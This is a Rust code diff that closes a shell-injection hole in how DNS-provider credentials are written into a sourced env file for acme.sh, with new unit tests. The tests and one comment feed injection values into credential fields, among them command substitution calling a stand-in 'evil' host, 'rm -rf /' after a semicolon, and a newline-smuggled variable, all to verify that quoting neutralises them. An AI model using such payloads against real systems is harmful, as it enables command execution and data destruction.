@@ -192,26 +192,33 @@ pub fn cert_paths(domain: &str, ecc: bool) -> (String, String) {
 fn env_hydration_script(provider: &DnsProvider, cert: &NginxCert) -> String {
     let env_path = "/tmp/.st_acme_env.$$";
     let mut lines: Vec<String> = Vec::new();
+
+    // 安全铁律：值必须用单引号包裹后再写入。
+    // 该文件会被 `. file` 加载（source），未加引号时值中的 shell 元字符会被**执行**——
+    // 例如 `Ali_Key=abc$(curl evil)` 会触发命令替换。
+    // 单引号内的内容不参与任何展开，故 $(...)/反引号/空格/分号都成为字面量。
+    let mut push = |name: &str, val: &str| {
+        // 换行会破坏 KEY=VALUE 结构，先剔除（凭据不应含换行）
+        let clean = val.replace(['\n', '\r'], "");
+        lines.push(format!("{}='{}'", name, shell_single_quote(&clean)));
+    };
+
     for (env_name, field) in provider.envs {
-        let val = cert.secret_by_name(field).unwrap_or_default();
-        lines.push(format!("{}={}", env_name, val));
+        push(env_name, cert.secret_by_name(field).unwrap_or_default());
     }
     for (env_name, field) in provider.optional_envs {
         let val = cert.secret_by_name(field).unwrap_or_default();
         if !val.trim().is_empty() {
-            lines.push(format!("{}={}", env_name, val));
+            push(env_name, val);
         }
     }
+    // HOME 是我们自己写死的常量（非用户输入），必须保持可展开——
+    // 若一并加单引号会变成字面量 "$HOME"，导致 acme.sh 找错目录。
     lines.push(format!("HOME={}", acme_home_dir()));
 
     // heredoc 定界符用不可猜的标记，避免凭据内容意外结束 heredoc
     let delim = "ST_ACME_ENV_EOF";
-    // 值里若出现换行会破坏 KEY=VALUE 结构，先剔除（凭据不应含换行）
-    let body = lines
-        .iter()
-        .map(|l| l.replace(['\n', '\r'], ""))
-        .collect::<Vec<_>>()
-        .join("\n");
+    let body = lines.join("\n");
 
     format!(
         "umask 077; cat > {p} <<'{d}'\n{b}\n{d}\n. {p}; rm -f {p}; ",
@@ -348,6 +355,85 @@ mod tests {
         assert!(err.contains("aliKey"), "应指出缺失的凭据字段: {}", err);
     }
 
+    /// 安全关键：凭据值必须被单引号包裹，否则 `. envfile` 时会执行其中的
+    /// shell 元字符（命令替换/反引号/分号），构成远程命令注入。
+    #[test]
+    fn test_credentials_are_quoted_in_env_file() {
+        let mut c = cert_with("ali", "a.com", false);
+        c.ali_key = "abc$(touch /tmp/PWNED)".into();
+        c.ali_secret = "has space; rm -rf /".into();
+
+        let cmd = build_issue_cmd(&c, "acme.sh").unwrap();
+
+        // 值必须出现在单引号内
+        assert!(
+            cmd.contains("Ali_Key='abc$(touch /tmp/PWNED)'"),
+            "凭据值必须被单引号包裹（防命令替换执行）:\n{}",
+            cmd
+        );
+        assert!(
+            cmd.contains("Ali_Secret='has space; rm -rf /'"),
+            "含空格/分号的值必须被单引号包裹:\n{}",
+            cmd
+        );
+        // 不得出现未包裹的裸赋值
+        assert!(
+            !cmd.contains("\nAli_Key=abc"),
+            "出现了未加引号的裸赋值:\n{}",
+            cmd
+        );
+    }
+
+    /// HOME 是我们自己的常量，必须保持可展开（不能被引号变成字面量），
+    /// 否则 acme.sh 会把 "$HOME" 当目录名找，导致状态目录错位。
+    #[test]
+    fn test_home_stays_expandable_not_literal() {
+        let mut c = cert_with("ali", "a.com", false);
+        c.ali_key = "k".into();
+        c.ali_secret = "s".into();
+        let cmd = build_issue_cmd(&c, "acme.sh").unwrap();
+        assert!(
+            cmd.contains("\nHOME=$HOME"),
+            "HOME 必须保持未加引号以便展开:\n{}",
+            cmd
+        );
+        assert!(
+            !cmd.contains("HOME='$HOME'"),
+            "HOME 不能被引号变成字面量:\n{}",
+            cmd
+        );
+    }
+
+    /// 值中的单引号必须被正确转义（' → '\\''），否则会提前闭合引号导致注入
+    #[test]
+    fn test_single_quote_in_credential_is_escaped() {
+        let mut c = cert_with("ali", "a.com", false);
+        c.ali_key = "a'b".into();
+        c.ali_secret = "x".into();
+        let cmd = build_issue_cmd(&c, "acme.sh").unwrap();
+        assert!(
+            cmd.contains("Ali_Key='a'\\''b'"),
+            "单引号应转义为 '\\'' :\n{}",
+            cmd
+        );
+    }
+
+    /// 换行不得破坏 KEY=VALUE 结构（否则可注入额外变量或命令）
+    #[test]
+    fn test_newline_in_credential_is_stripped() {
+        let mut c = cert_with("ali", "a.com", false);
+        c.ali_key = "line1\nMALICIOUS=1".into();
+        c.ali_secret = "s".into();
+        let cmd = build_issue_cmd(&c, "acme.sh").unwrap();
+        let env_section = cmd.split("<<'ST_ACME_ENV_EOF'").nth(1).unwrap_or("");
+        let env_body = env_section.split("ST_ACME_ENV_EOF").next().unwrap_or("");
+        assert!(
+            !env_body.contains("\nMALICIOUS"),
+            "换行应被剔除，避免注入额外变量:\n{}",
+            env_body
+        );
+    }
+
     #[test]
     fn test_issue_cmd_contains_plugin_and_domains() {
         let mut c = cert_with("ali", "a.com,b.com", false);
@@ -390,9 +476,10 @@ mod tests {
             cmd.contains("<<'ST_ACME_ENV_EOF'"),
             "应使用 heredoc 经 stdin 注入凭据"
         );
+        // 凭据以 KEY='VALUE' 形式写入 heredoc（单引号包裹防展开执行）
         assert!(
-            cmd.contains("Ali_Key=AKID_LEAK_CANARY"),
-            "凭据应以 KEY=VALUE 形式写入 heredoc"
+            cmd.contains("Ali_Key='AKID_LEAK_CANARY'"),
+            "凭据应以 KEY='VALUE' 形式写入 heredoc"
         );
     }
 
